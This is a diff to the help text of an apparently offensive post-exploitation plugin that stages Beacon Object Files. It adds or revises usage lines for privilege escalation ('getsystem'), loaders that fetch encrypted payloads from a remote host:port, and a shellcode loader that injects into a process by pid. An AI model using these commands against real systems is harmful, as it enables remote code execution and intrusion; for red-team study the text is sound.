@@ -17,8 +17,10 @@ description: |
     probofs                          stage every probofs BOF (primary usage)
     bof_stage probofs_getsystem      re-stage one BOF from the catalog
     bof_run probofs_getsystem <beacon_id> [--wait 30]
-    bof_run probofs_loader <beacon_id> host:port,cipher.bin,key.bin --wait 40
-    bof_run probofs_shellcodeloader <beacon_id> port,dll,func,host:port,shellcode.bin --wait 60
+    bof_run probofs_iat_resolve <beacon_id> GetTickCount64 --wait 30
+    bof_run probofs_loader <beacon_id> host:port/cipher.bin/key.bin --wait 40
+    bof_run probofs_loader_fluc <beacon_id> "host:port/cipher.bin/key.bin 1" --wait 40
+    bof_run probofs_shellcodeloader <beacon_id> pid/dll/func/host:port/shellcode.bin --wait 60
   Every staged name is listed with bof_catalog and bof_list.
 author: Grisuno
 version: "1.0"
